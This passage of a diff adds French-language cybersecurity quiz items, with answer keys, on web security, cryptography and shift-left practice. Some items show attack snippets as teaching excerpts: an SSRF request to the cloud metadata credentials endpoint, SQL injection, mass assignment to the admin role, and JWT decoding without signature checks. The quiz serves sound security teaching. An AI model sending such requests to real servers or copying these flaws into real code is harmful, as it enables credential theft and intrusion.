+      "enonce": "Une application génère un aperçu de n'importe quelle URL fournie. Pourquoi cette requête est-elle grave sur un serveur cloud ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "GET /apercu?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/app-role"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est une XSS"
+        },
+        {
+          "id": "b",
+          "texte": "C'est une simple redirection sans risque"
+        },
+        {
+          "id": "c",
+          "texte": "SSRF : le serveur lit l'API de métadonnées et renvoie des identifiants cloud temporaires"
+        },
+        {
+          "id": "d",
+          "texte": "L'adresse n'existe pas"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Limite les destinations à une liste blanche, bloque les adresses internes et impose IMDSv2.",
+      "explication_erreur": "169.254.169.254 est l'adresse de métadonnées, joignable seulement depuis l'instance : le serveur sert de relais.",
+      "termes_lexique": [
+        "ssrf",
+        "iam"
+      ]
+    },
+    {
+      "id": "q-secweb-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
+      "enonce": "Ce code utilise un ORM. Est-il protégé contre l'injection ?",
+      "extrait": {
+        "langage": "python",
+        "code": "tri = request.args.get('tri', 'nom')\nclients = db.session.execute(text(f\"SELECT * FROM clients ORDER BY {tri}\"))"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Oui, un ORM protège toujours"
+        },
+        {
+          "id": "b",
+          "texte": "Oui, ORDER BY ne peut pas être injecté"
+        },
+        {
+          "id": "c",
+          "texte": "Non, mais seulement en MySQL"
+        },
+        {
+          "id": "d",
+          "texte": "Non : le texte brut est concaténé ; il faut comparer tri à une liste blanche de colonnes"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Un nom de colonne ne se paramètre pas : on vérifie qu'il fait partie des colonnes autorisées.",
+      "explication_erreur": "L'ORM protège quand on l'utilise normalement, pas quand on lui passe du SQL concaténé.",
+      "termes_lexique": [
+        "injection"
+      ]
+    },
+    {
+      "id": "q-secweb-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
+      "enonce": "Que révèle cette réponse d'API sur un compte qui vient de s'inscrire ?",
+      "extrait": {
+        "langage": "json",
+        "code": "PATCH /api/moi  {\"pseudo\": \"alice\", \"role\": \"admin\"}\n→ 200 {\"id\": 87, \"pseudo\": \"alice\", \"role\": \"admin\"}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'API accepte tous les champs envoyés (mass assignment) : l'utilisateur s'est donné le rôle admin"
+        },
+        {
+          "id": "b",
+          "texte": "Tout est normal"
+        },
+        {
+          "id": "c",
+          "texte": "Une XSS"
+        },
+        {
+          "id": "d",
+          "texte": "Un problème de performance"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Le serveur doit n'accepter qu'une liste explicite de champs modifiables par l'utilisateur.",
+      "explication_erreur": "C'est un contrôle d'accès cassé : le rôle ne doit jamais être modifiable par le client.",
+      "termes_lexique": [
+        "controle-acces"
+      ]
+    },
+    {
+      "id": "q-secweb-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
+      "enonce": "Pourquoi un WAF devant l'application ne suffit-il pas à corriger une injection SQL ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Parce qu'un WAF ralentit le site"
+        },
+        {
+          "id": "b",
+          "texte": "Il bloque des motifs connus mais peut être contourné ; la faille reste dans le code"
+        },
+        {
+          "id": "c",
+          "texte": "Parce qu'il ne fonctionne qu'en HTTP"
+        },
+        {
+          "id": "d",
+          "texte": "Il suffit, aucune correction n'est nécessaire"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Le WAF est une couche en plus ; la correction reste la requête paramétrée, avec un test pour éviter la régression.",
+      "explication_erreur": "Des encodages ou syntaxes différentes contournent souvent les règles d'un WAF.",
+      "termes_lexique": [
+        "injection",
+        "defense-profondeur"
+      ]
+    },
+    {
+      "id": "q-secweb-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
+      "enonce": "Quelle est la meilleure façon de vérifier qu'une correction de contrôle d'accès tient dans le temps ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Relire le code une fois"
+        },
+        {
+          "id": "b",
+          "texte": "Demander aux utilisateurs de signaler les bugs"
+        },
+        {
+          "id": "c",
+          "texte": "Un test automatisé qui vérifie qu'un utilisateur reçoit 403 sur la ressource d'un autre, lancé dans la CI"
+        },
+        {
+          "id": "d",
+          "texte": "Désactiver l'API"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Le test échoue si la faille revient lors d'une future modification.",
+      "explication_erreur": "Une relecture ponctuelle n'empêche pas une régression plus tard.",
+      "termes_lexique": [
+        "controle-acces",
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secweb-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-web",
+      "difficulte": "avance",
+      "enonce": "Pourquoi les mauvaises configurations sont-elles si haut dans l'OWASP Top 10 ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Parce qu'elles sont impossibles à corriger"
+        },
+        {
+          "id": "b",
+          "texte": "Parce qu'elles ne concernent que Windows"
+        },
+        {
+          "id": "c",
+          "texte": "Parce que les scanners les inventent"
+        },
+        {
+          "id": "d",
+          "texte": "Valeurs par défaut, comptes de démo, listing de répertoires ou console d'administration exposée sont fréquents et faciles à trouver"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Le durcissement et le scan d'IaC en éliminent une grande partie avant la mise en ligne.",
+      "explication_erreur": "Elles se corrigent bien, à condition de les chercher systématiquement.",
+      "termes_lexique": [
+        "owasp-top-10",
+        "scan-iac"
+      ]
+    },
+    {
+      "id": "q-seccry-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "debutant",
+      "enonce": "Quelle est la différence entre hacher et chiffrer ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Un hachage est à sens unique ; un chiffrement se déchiffre avec la clé"
+        },
+        {
+          "id": "b",
+          "texte": "Aucune, ce sont des synonymes"
+        },
+        {
+          "id": "c",
+          "texte": "Le hachage est plus sûr pour stocker un fichier secret qu'on veut relire"
+        },
+        {
+          "id": "d",
+          "texte": "Le chiffrement ne sert qu'aux mots de passe"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Hachage : vérifier l'intégrité ou un mot de passe. Chiffrement : protéger une donnée qu'on veut relire.",
+      "explication_erreur": "On ne peut pas retrouver la donnée à partir d'un hachage.",
+      "termes_lexique": [
+        "hachage",
+        "chiffrement"
+      ]
+    },
+    {
+      "id": "q-seccry-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "debutant",
+      "enonce": "Un collègue dit que le mot de passe est protégé car il est en Base64. Qu'en penses-tu ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "DB_PASSWORD: U3VwZXJTZWNyZXQxMjM="
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est sûr, Base64 est un chiffrement"
+        },
+        {
+          "id": "b",
+          "texte": "Base64 est un encodage, pas une protection : n'importe qui peut le décoder"
+        },
+        {
+          "id": "c",
+          "texte": "C'est sûr si la chaîne finit par ="
+        },
+        {
+          "id": "d",
+          "texte": "C'est un hachage irréversible"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "echo U3VwZXJTZWNyZXQxMjM= | base64 -d affiche le mot de passe en clair.",
+      "explication_erreur": "Base64 n'a pas de clé : il sert à transporter des octets, pas à les cacher.",
+      "termes_lexique": [
+        "chiffrement",
+        "secret"
+      ]
+    },
+    {
+      "id": "q-seccry-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "debutant",
+      "enonce": "Comment doit-on stocker les mots de passe des utilisateurs ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "En clair dans une table protégée"
+        },
+        {
+          "id": "b",
+          "texte": "Chiffrés en AES avec une clé dans le code"
+        },
+        {
+          "id": "c",
+          "texte": "Avec un hachage lent et salé comme Argon2id ou bcrypt"
+        },
+        {
+          "id": "d",
+          "texte": "Hachés en MD5"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Lent pour ralentir les attaques, salé pour que deux mots identiques donnent des hachages différents.",
+      "explication_erreur": "En clair ou chiffrés, ils sont récupérables ; MD5 est bien trop rapide à casser.",
+      "termes_lexique": [
+        "hachage"
+      ]
+    },
+    {
+      "id": "q-seccry-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "debutant",
+      "enonce": "Qu'apporte le MFA ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il remplace le chiffrement"
+        },
+        {
+          "id": "b",
+          "texte": "Il accélère la connexion"
+        },
+        {
+          "id": "c",
+          "texte": "Il supprime le besoin de mots de passe forts"
+        },
+        {
+          "id": "d",
+          "texte": "Un mot de passe volé ne suffit plus à se connecter"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Il faut une seconde preuve, comme une clé de sécurité ou une application d'authentification.",
+      "explication_erreur": "Le MFA s'ajoute aux autres protections, il ne les remplace pas.",
+      "termes_lexique": [
+        "mfa"
+      ]
+    },
+    {
+      "id": "q-seccry-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "debutant",
+      "enonce": "Dans une paire de clés asymétriques, laquelle peut-on partager ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La clé publique"
+        },
+        {
+          "id": "b",
+          "texte": "La clé privée"
+        },
+        {
+          "id": "c",
+          "texte": "Les deux"
+        },
+        {
+          "id": "d",
+          "texte": "Aucune"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "La clé publique sert à chiffrer pour toi ou vérifier tes signatures ; la privée ne quitte jamais ton poste.",
+      "explication_erreur": "Partager la clé privée permettrait à n'importe qui de signer ou déchiffrer à ta place.",
+      "termes_lexique": [
+        "chiffrement"
+      ]
+    },
+    {
+      "id": "q-seccry-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Que vérifie cette commande ?",
+      "extrait": {
+        "langage": "bash",
+        "code": "$ sha256sum -c terraform_1.9.0_SHA256SUMS --ignore-missing\nterraform_1.9.0_linux_amd64.zip: OK"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Que le fichier est chiffré"
+        },
+        {
+          "id": "b",
+          "texte": "Que le fichier téléchargé correspond exactement à l'empreinte publiée"
+        },
+        {
+          "id": "c",
+          "texte": "Que le fichier ne contient pas de virus"
+        },
+        {
+          "id": "d",
+          "texte": "Que Terraform est à jour"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "C'est l'intégrité. Pour prouver que l'empreinte vient bien de l'éditeur, on vérifie aussi la signature du fichier SHA256SUMS.",
+      "explication_erreur": "Une empreinte ne dit rien du contenu malveillant ni de la version la plus récente.",
+      "termes_lexique": [
+        "hachage"
+      ]
+    },
+    {
+      "id": "q-seccry-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi deux utilisateurs avec le même mot de passe ont-ils des hachages différents ?",
+      "extrait": {
+        "langage": "texte",
+        "code": "alice : $argon2id$v=19$m=65536,t=3,p=4$2nX8…$Hq0P…\nbob   : $argon2id$v=19$m=65536,t=3,p=4$Vb1k…$7cLe…"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Argon2 est défectueux"
+        },
+        {
+          "id": "b",
+          "texte": "Les mots de passe sont en fait différents"
+        },
+        {
+          "id": "c",
+          "texte": "Chaque hachage utilise un sel aléatoire différent, stocké avec lui"
+        },
+        {
+          "id": "d",
+          "texte": "Le serveur ajoute la date"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Le sel empêche les tables précalculées et cache les mots de passe identiques.",
+      "explication_erreur": "Le sel est visible dans la chaîne (après les paramètres) : c'est normal.",
+      "termes_lexique": [
+        "hachage"
+      ]
+    },
+    {
+      "id": "q-seccry-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Que contient ce JWT décodé, et que doit vérifier l'API avant de l'accepter ?",
+      "extrait": {
+        "langage": "json",
+        "code": "{\"alg\":\"RS256\",\"typ\":\"JWT\"}\n{\"iss\":\"https://auth.exemple.fr\",\"sub\":\"87\",\"aud\":\"api-shop\",\"exp\":1797300000,\"role\":\"client\"}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Rien, il est chiffré donc sûr"
+        },
+        {
+          "id": "b",
+          "texte": "Seulement que le champ role existe"
+        },
+        {
+          "id": "c",
+          "texte": "Seulement le format JSON"
+        },
+        {
+          "id": "d",
+          "texte": "Signature, émetteur (iss), audience (aud) et expiration (exp)"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Le contenu d'un JWT est lisible par tous : sa valeur vient de la signature, vérifiée avec la clé publique de l'émetteur.",
+      "explication_erreur": "Un JWT est signé, pas chiffré : sans vérification, n'importe qui peut en fabriquer un.",
+      "termes_lexique": [
+        "oidc-jwt"
+      ]
+    },
+    {
+      "id": "q-seccry-009",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Quel second facteur résiste le mieux au phishing ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une clé FIDO2 ou une passkey"
+        },
+        {
+          "id": "b",
+          "texte": "Un code reçu par SMS"
+        },
+        {
+          "id": "c",
+          "texte": "Une question secrète"
+        },
+        {
+          "id": "d",
+          "texte": "Un second mot de passe"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "La clé vérifie le nom du site : elle ne répond pas sur un faux domaine.",
+      "explication_erreur": "Un code SMS ou TOTP peut être saisi sur un faux site et relayé en direct ; une question secrète n'est pas un second facteur distinct.",
+      "termes_lexique": [
+        "mfa"
+      ]
+    },
+    {
+      "id": "q-seccry-010",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi TLS utilise-t-il à la fois de l'asymétrique et du symétrique ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour doubler la sécurité en chiffrant deux fois"
+        },
+        {
+          "id": "b",
+          "texte": "L'asymétrique sert à s'authentifier et échanger une clé ; le symétrique, rapide, chiffre ensuite tout le trafic"
+        },
+        {
+          "id": "c",
+          "texte": "Par compatibilité avec les vieux navigateurs"
+        },
+        {
+          "id": "d",
+          "texte": "Le symétrique sert seulement aux certificats"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "On profite de la sûreté de l'échange par clé publique et de la vitesse d'AES.",
+      "explication_erreur": "Il n'y a pas de double chiffrement : chaque mécanisme a son rôle.",
+      "termes_lexique": [
+        "tls",
+        "chiffrement"
+      ]
+    },
+    {
+      "id": "q-seccry-011",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Que signale cette sortie ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ openssl s_client -connect api.exemple.fr:443 </dev/null 2>/dev/null | openssl x509 -noout -dates -subject\nnotBefore=Sep 10 00:00:00 2026 GMT\nnotAfter=Dec 09 23:59:59 2026 GMT\nsubject=CN = api.exemple.fr"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Tout va bien"
+        },
+        {
+          "id": "b",
+          "texte": "Le certificat n'est pas encore valide"
+        },
+        {
+          "id": "c",
+          "texte": "Le certificat a expiré le 9 décembre : les clients vont refuser la connexion"
+        },
+        {
+          "id": "d",
+          "texte": "Le nom du certificat ne correspond pas"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Automatise le renouvellement (cert-manager, ACME) et alerte avant l'échéance.",
+      "explication_erreur": "notAfter est dépassé ; le nom, lui, correspond bien.",
+      "termes_lexique": [
+        "tls"
+      ]
+    },
+    {
+      "id": "q-seccry-012",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi utiliser OIDC pour que la CI accède au cloud plutôt qu'une clé stockée dans les variables ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "C'est plus rapide à écrire"
+        },
+        {
+          "id": "b",
+          "texte": "Les variables de CI ne fonctionnent pas avec le cloud"
+        },
+        {
+          "id": "c",
+          "texte": "OIDC chiffre le code source"
+        },
+        {
+          "id": "d",
+          "texte": "La CI reçoit des identifiants temporaires liés au projet et à la branche ; aucune clé permanente ne peut fuiter"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Le fournisseur cloud fait confiance au jeton signé de GitLab ou GitHub, avec des conditions précises.",
+      "explication_erreur": "Les variables fonctionnent, mais une clé permanente est un secret de plus à protéger et faire tourner.",
+      "termes_lexique": [
+        "oidc-jwt",
+        "zero-trust"
+      ]
+    },
+    {
+      "id": "q-seccry-013",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Ce code vérifie un JWT. Quel est le problème ?",
+      "extrait": {
+        "langage": "python",
+        "code": "payload = jwt.decode(token, options={\"verify_signature\": False})\nif payload[\"role\"] == \"admin\":\n    autoriser()"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "La signature n'est pas vérifiée : n'importe qui peut forger un jeton avec role admin"
+        },
+        {
+          "id": "b",
+          "texte": "Aucun problème"
+        },
+        {
+          "id": "c",
+          "texte": "Le champ role devrait s'appeler roles"
+        },
+        {
+          "id": "d",
+          "texte": "Le décodage est trop lent"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Vérifie la signature avec la clé de l'émetteur, impose l'algorithme attendu, et contrôle iss, aud et exp.",
+      "explication_erreur": "Sans signature vérifiée, le contenu du jeton est une simple déclaration de l'utilisateur.",
+      "termes_lexique": [
+        "oidc-jwt"
+      ]
+    },
+    {
+      "id": "q-seccry-014",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Pourquoi SHA-256 seul est-il un mauvais choix pour stocker des mots de passe, alors qu'il est sûr pour l'intégrité ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il est cassé"
+        },
+        {
+          "id": "b",
+          "texte": "Il est trop rapide : une carte graphique en calcule des milliards par seconde pour deviner les mots de passe"
+        },
+        {
+          "id": "c",
+          "texte": "Il produit des empreintes trop courtes"
+        },
+        {
+          "id": "d",
+          "texte": "Il n'existe pas en Python"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Argon2id ou bcrypt sont volontairement lents et coûteux en mémoire, avec un réglage qui suit la puissance du matériel.",
+      "explication_erreur": "SHA-256 n'est pas cassé ; c'est sa rapidité qui aide l'attaquant.",
+      "termes_lexique": [
+        "hachage"
+      ]
+    },
+    {
+      "id": "q-seccry-015",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Une clé de chiffrement AES est écrite dans le code source pour chiffrer les sauvegardes. Quel est le risque principal ?",
+      "extrait": {
+        "langage": "python",
+        "code": "CLE = b\"0f1e2d3c4b5a69788796a5b4c3d2e1f0\"\ncipher = AES.new(CLE, AES.MODE_GCM)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "AES est trop faible"
+        },
+        {
+          "id": "b",
+          "texte": "Le mode GCM est interdit"
+        },
+        {
+          "id": "c",
+          "texte": "Toute personne qui lit le dépôt peut déchiffrer toutes les sauvegardes, passées et futures"
+        },
+        {
+          "id": "d",
+          "texte": "La clé est trop longue"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "La clé va dans un KMS ou un gestionnaire de secrets, avec une rotation possible.",
+      "explication_erreur": "AES-GCM est un bon choix ; c'est l'emplacement de la clé qui pose problème.",
+      "termes_lexique": [
+        "chiffrement",
+        "gestionnaire-secrets"
+      ]
+    },
+    {
+      "id": "q-seccry-016",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Une application stocke les jetons de session dans le localStorage du navigateur. Quel risque cela aggrave-t-il ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le jeton expire plus vite"
+        },
+        {
+          "id": "b",
+          "texte": "Le jeton devient trop gros"
+        },
+        {
+          "id": "c",
+          "texte": "Aucun risque"
+        },
+        {
+          "id": "d",
+          "texte": "Une XSS peut lire le jeton et l'envoyer à l'attaquant ; un cookie HttpOnly n'est pas lisible par JavaScript"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Préfère un cookie HttpOnly, Secure et SameSite, avec une durée de vie courte.",
+      "explication_erreur": "Le localStorage est accessible à tout script de la page, y compris un script injecté.",
+      "termes_lexique": [
+        "xss",
+        "oidc-jwt"
+      ]
+    },
+    {
+      "id": "q-seccry-017",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Que garantit une signature numérique que le chiffrement seul ne garantit pas ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "L'origine et l'intégrité : la donnée vient bien du détenteur de la clé privée et n'a pas été modifiée"
+        },
+        {
+          "id": "b",
+          "texte": "La confidentialité"
+        },
+        {
+          "id": "c",
+          "texte": "La disponibilité"
+        },
+        {
+          "id": "d",
+          "texte": "La compression"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "On signe avec la clé privée, n'importe qui vérifie avec la clé publique.",
+      "explication_erreur": "Une signature ne cache pas le contenu : elle prouve qui l'a produit.",
+      "termes_lexique": [
+        "signature-artefacts",
+        "chiffrement"
+      ]
+    },
+    {
+      "id": "q-seccry-018",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-crypto-identite",
+      "difficulte": "avance",
+      "enonce": "Un ancien employé avait un compte local sur chaque serveur et application. Quelle approche aurait évité d'oublier un accès à son départ ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Changer le mot de passe Wi-Fi"
+        },
+        {
+          "id": "b",
+          "texte": "Une identité centralisée (SSO avec OIDC ou LDAP) : désactiver le compte coupe tous les accès"
+        },
+        {
+          "id": "c",
+          "texte": "Supprimer ses e-mails"
+        },
+        {
+          "id": "d",
+          "texte": "Attendre que ses mots de passe expirent"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un seul compte à désactiver, et des journaux de connexion centralisés.",
+      "explication_erreur": "Des comptes locaux dispersés sont souvent oubliés et restent actifs des mois.",
+      "termes_lexique": [
+        "oidc-jwt",
+        "iam"
+      ]
+    },
+    {
+      "id": "q-secsl-001",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "debutant",
+      "enonce": "Que veut dire « shift-left » en sécurité ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Confier la sécurité à l'équipe de gauche"
+        },
+        {
+          "id": "b",
+          "texte": "Faire la sécurité seulement en production"
+        },
+        {
+          "id": "c",
+          "texte": "Déplacer les contrôles de sécurité le plus tôt possible dans le cycle de développement"
+        },
+        {
+          "id": "d",
+          "texte": "Supprimer l'audit final"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Corriger à la conception ou dans la merge request coûte bien moins cher qu'en production.",
+      "explication_erreur": "L'audit final peut rester ; on ajoute des contrôles plus tôt.",
+      "termes_lexique": [
+        "threat-modeling"
+      ]
+    },
+    {
+      "id": "q-secsl-002",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "debutant",
+      "enonce": "Que fait un outil de SAST ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il attaque l'application en fonctionnement"
+        },
+        {
+          "id": "b",
+          "texte": "Il compresse les images Docker"
+        },
+        {
+          "id": "c",
+          "texte": "Il surveille les serveurs en production"
+        },
+        {
+          "id": "d",
+          "texte": "Il analyse le code source sans l'exécuter pour trouver des failles"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Il repère par exemple une requête SQL concaténée ou une fonction dangereuse.",
+      "explication_erreur": "Attaquer l'application qui tourne, c'est le DAST.",
+      "termes_lexique": [
+        "sast"
+      ]
+    },
+    {
+      "id": "q-secsl-003",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "debutant",
+      "enonce": "Que fait un outil de DAST comme OWASP ZAP ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il teste l'application en fonctionnement en lui envoyant des requêtes piégées"
+        },
+        {
+          "id": "b",
+          "texte": "Il lit le code source"
+        },
+        {
+          "id": "c",
+          "texte": "Il génère un SBOM"
+        },
+        {
+          "id": "d",
+          "texte": "Il chiffre la base de données"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Il voit l'application comme un attaquant, sans accès au code.",
+      "explication_erreur": "Lire le code, c'est le SAST ; lister les composants, le SBOM.",
+      "termes_lexique": [
+        "dast"
+      ]
+    },
+    {
+      "id": "q-secsl-004",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "debutant",
+      "enonce": "À quel moment est-il le plus utile de détecter un secret dans le code ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Uniquement une fois par an"
+        },
+        {
+          "id": "b",
+          "texte": "Avant le commit, avec un hook pre-commit, puis à nouveau en CI"
+        },
+        {
+          "id": "c",
+          "texte": "Après la mise en production"
+        },
+        {
+          "id": "d",
+          "texte": "Jamais, les dépôts sont privés"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un secret poussé reste dans l'historique Git : mieux vaut l'arrêter avant.",
+      "explication_erreur": "Un dépôt privé peut être cloné, fuité ou rendu public par erreur.",
+      "termes_lexique": [
+        "detection-secrets"
+      ]
+    },
+    {
+      "id": "q-secsl-005",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "debutant",
+      "enonce": "Que fait le threat modeling ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Tester les performances"
+        },
+        {
+          "id": "b",
+          "texte": "Écrire la documentation utilisateur"
+        },
+        {
+          "id": "c",
+          "texte": "Chercher les menaces sur un schéma du système avant de le construire"
+        },
+        {
+          "id": "d",
+          "texte": "Choisir le langage de programmation"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "On anticipe les attaques possibles et on en tire des exigences et des tests.",
+      "explication_erreur": "Ce n'est pas un test de charge : on raisonne sur les flux et les frontières de confiance.",
+      "termes_lexique": [
+        "threat-modeling"
+      ]
+    },
+    {
+      "id": "q-secsl-006",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Que signifie le S de STRIDE, et quelle protection lui répond ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Scan : un antivirus"
+        },
+        {
+          "id": "b",
+          "texte": "Sauvegarde : un backup"
+        },
+        {
+          "id": "c",
+          "texte": "Secret : un coffre-fort"
+        },
+        {
+          "id": "d",
+          "texte": "Spoofing (usurpation d'identité) : authentification forte comme le MFA"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "STRIDE : Spoofing, Tampering, Repudiation, Information disclosure, Denial of service, Elevation of privilege.",
+      "explication_erreur": "Chaque lettre est une catégorie de menace, pas un outil.",
+      "termes_lexique": [
+        "threat-modeling",
+        "mfa"
+      ]
+    },
+    {
+      "id": "q-secsl-007",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Que signale Gitleaks dans ce rapport ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ gitleaks detect --source . --redact\nFinding:     aws_secret_access_key = REDACTED\nSecret:      REDACTED\nRuleID:      aws-access-token\nFile:        config/settings.py\nCommit:      9c1e4b2\nAuthor:      alice\n1 leaks found"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une clé AWS a été commitée : il faut la révoquer, puis la retirer du code"
+        },
+        {
+          "id": "b",
+          "texte": "Une fausse alerte à ignorer"
+        },
+        {
+          "id": "c",
+          "texte": "Un fichier trop gros"
+        },
+        {
+          "id": "d",
+          "texte": "Un conflit de merge"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Supprimer le fichier ne suffit pas : la clé reste dans l'historique et a pu être copiée. On la révoque d'abord.",
+      "explication_erreur": "Une clé dans un commit est considérée comme compromise.",
+      "termes_lexique": [
+        "detection-secrets",
+        "secret"
+      ]
+    },
+    {
+      "id": "q-secsl-008",
+      "module_id": "cybersecurite",
+      "sous_module_id": "sec-shift-left",
+      "difficulte": "intermediaire",
+      "enonce": "Que reproche Checkov à ce code Terraform ?",
+      "extrait": {
+        "langage": "hcl",
+        "code": "resource \"aws_security_group_rule\" \"ssh\" {\n  type        = \"ingress\"\n  from_port   = 22\n  to_port     = 22\n  protocol    = \"tcp\"\n  cidr_blocks = [\"0.0.0.0/0\"]\n}"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le port 22 n'existe pas"
+        },
+        {
+          "id": "b",
+          "texte": "SSH est ouvert à tout Internet : il faut limiter la source à une adresse de bastion ou de VPN"
+        },
+        {
